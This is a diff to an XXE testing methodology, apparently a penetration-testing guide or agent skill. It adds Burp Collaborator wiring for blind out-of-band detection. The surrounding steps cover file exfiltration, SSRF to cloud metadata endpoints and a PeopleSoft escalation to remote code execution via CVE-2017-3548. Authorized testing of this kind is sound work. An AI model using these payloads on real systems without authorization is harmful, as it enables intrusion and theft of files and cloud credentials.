@@ -229,6 +229,8 @@ lxml
 
 4. **If no reflection, pivot to Blind OOB** — Set up an OOB listener (Burp Collaborator, interactsh, `openswarm-oob`, or a self-hosted netcat server). Inject an external entity pointing to your callback URL. Confirm DNS/HTTP hit to validate the parser is making outbound connections.
 
+   **Burp wiring:** Call `burp_generate_collaborator_payload()` → embed the Collaborator domain as the SYSTEM entity URI (e.g., `<!ENTITY xxe SYSTEM "http://<collab>/xxe">`) → send via `burp_send_http1_request()` → poll `burp_get_collaborator_interactions(payloadId)` at 5s, 15s, 60s for DNS/HTTP callbacks confirming the XML parser resolves external entities.
+
 5. **Escalate Blind OOB to file exfiltration** — Use a two-stage payload: first entity loads local file, second entity sends it OOB via HTTP parameter or DNS exfiltration.
 
 6. **Test SSRF pivot** — Point the external entity at internal network addresses (`http://169.254.169.254/latest/meta-data/`, `http://10.0.0.1/`, `http://localhost:8080/admin`, **`http://metadata.google.internal/computeMetadata/v1beta1/...`** for GCP). Look for differences in response timing or error messages. If the parser runs in a Java container (PeopleSoft), the SSRF can reach `http://localhost:80/pspc/services/AdminService` → **deploy a WSDD Axis service → RCE** (CVE-2017-3548).
